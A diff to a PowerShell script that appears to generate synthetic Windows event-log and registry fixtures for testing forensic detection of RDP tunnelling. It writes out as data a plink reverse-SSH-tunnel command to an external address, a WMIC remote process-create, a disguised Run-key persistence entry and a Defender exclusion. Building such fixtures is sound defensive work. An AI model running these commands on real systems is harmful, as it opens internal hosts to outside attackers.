@@ -112,6 +112,17 @@ $ev += Ev $tIn.AddMinutes(10).AddSeconds(2) 21 $SysmonChan $SysmonProv $ws ([ord
 $ev += Ev $tIn.AddMinutes(24) 4688 'Security' $SecProv $ws ([ordered]@{ SubjectUserName = 'jdoe'; NewProcessName = 'C:\Windows\System32\wbem\WMIC.exe'; CommandLine = 'wmic /node:10.10.1.30 process call create "cmd.exe /c whoami"'; ParentProcessName = 'C:\Windows\System32\cmd.exe' })
 $ev += Ev $tIn.AddSeconds(-3) 1149 'Microsoft-Windows-TerminalServices-RemoteConnectionManager/Operational' 'Microsoft-Windows-TerminalServices-RemoteConnectionManager' $ws $null @{ EventXML = [ordered]@{ Param1 = 'jdoe'; Param2 = 'CORP'; Param3 = '203.0.113.45' } }
 $ev += Ev $tIn.AddSeconds(2) 21 'Microsoft-Windows-TerminalServices-LocalSessionManager/Operational' 'Microsoft-Windows-TerminalServices-LocalSessionManager' $ws $null @{ EventXML = [ordered]@{ User = 'CORP\jdoe'; SessionID = '2'; Address = '203.0.113.45' } }
+# RDP tunnelled to the host itself: plink -R forwards the attacker's RDP to WS01's own address,
+# so 1149/21/4624 show WS01 (10.10.1.21) as the source; an RDP logon from loopback; one from the
+# default gateway (port forward on the router); a console logon (Address LOCAL) that must not count
+$tTun = $tIn.AddMinutes(50)
+$ev += Ev $tTun 4688 'Security' $SecProv $ws ([ordered]@{ SubjectUserName = 'jdoe'; NewProcessName = 'C:\Users\Public\plink.exe'; CommandLine = 'C:\Users\Public\plink.exe -ssh -R 3390:10.10.1.21:3389 tun@203.0.113.45 -N'; ParentProcessName = 'C:\Windows\System32\cmd.exe' })
+$ev += Ev $tTun.AddMinutes(1) 1149 'Microsoft-Windows-TerminalServices-RemoteConnectionManager/Operational' 'Microsoft-Windows-TerminalServices-RemoteConnectionManager' $ws $null @{ EventXML = [ordered]@{ Param1 = 'svc_backup'; Param2 = 'CORP'; Param3 = '10.10.1.21' } }
+$ev += Logon $tTun.AddMinutes(1).AddSeconds(2) $ws 'svc_backup' '10' '10.10.1.21' 'WS01' '0x7B01'
+$ev += Ev $tTun.AddMinutes(1).AddSeconds(4) 21 $LsmChan $LsmProv $ws $null @{ EventXML = [ordered]@{ User = 'CORP\svc_backup'; SessionID = '3'; Address = '10.10.1.21' } }
+$ev += Ev $tTun.AddMinutes(5) 21 $LsmChan $LsmProv $ws $null @{ EventXML = [ordered]@{ User = 'CORP\helpdesk'; SessionID = '4'; Address = '127.0.0.1' } }
+$ev += Ev $tTun.AddMinutes(8) 1149 'Microsoft-Windows-TerminalServices-RemoteConnectionManager/Operational' 'Microsoft-Windows-TerminalServices-RemoteConnectionManager' $ws $null @{ EventXML = [ordered]@{ Param1 = 'scanner'; Param2 = 'CORP'; Param3 = '10.10.1.1' } }
+$ev += Ev $tTun.AddMinutes(9) 21 $LsmChan $LsmProv $ws $null @{ EventXML = [ordered]@{ User = 'CORP\jdoe'; SessionID = '1'; Address = 'LOCAL' } }
 # Execution
 # Command lines are deliberately harmless (a real download cradle or
 # credential-dumping command in this file gets it blocked by Defender/AMSI);
@@ -164,6 +175,8 @@ function Reg($hive, $cat, $desc, $key, $name, $data, $t) {
 Write-Csv @(
     Reg 'C:\Windows\System32\config\SYSTEM' 'System Info' 'ComputerName' 'ControlSet001\Control\ComputerName\ComputerName' 'ComputerName' 'WS01' $d0.AddDays(-200)
     Reg 'C:\Windows\System32\config\SYSTEM' 'Network' 'Interfaces' 'ControlSet001\Services\Tcpip\Parameters\Interfaces\{a1}' 'DhcpIPAddress' '10.10.1.21' $d0.AddDays(-1)
+    Reg 'C:\Windows\System32\config\SYSTEM' 'Network' 'Interfaces' 'ControlSet001\Services\Tcpip\Parameters\Interfaces\{a1}' 'DhcpDefaultGateway' '10.10.1.1' $d0.AddDays(-1)
+    Reg 'C:\Windows\System32\config\SYSTEM' 'Network' 'PortProxy' 'ControlSet001\Services\PortProxy\v4tov4\tcp' '0.0.0.0/3390' '10.10.1.21/3389' $tIn.AddMinutes(49)
     Reg 'C:\Users\jdoe\NTUSER.DAT' 'Autoruns' 'Run' 'Software\Microsoft\Windows\CurrentVersion\Run' 'OneDrive' '"C:\Users\jdoe\AppData\Local\Microsoft\OneDrive\OneDrive.exe" /background' $d0.AddDays(-50)
     Reg 'C:\Users\jdoe\NTUSER.DAT' 'Autoruns' 'Run' 'Software\Microsoft\Windows\CurrentVersion\Run' 'Updater' 'C:\Users\Public\svchost.exe -k netsvc' $tIn.AddMinutes(9)
     Reg 'C:\Windows\System32\config\SOFTWARE' 'Antivirus' 'Defender exclusions' 'Microsoft\Windows Defender\Exclusions\Paths' 'C:\Users\Public' '0' $tIn.AddMinutes(6)
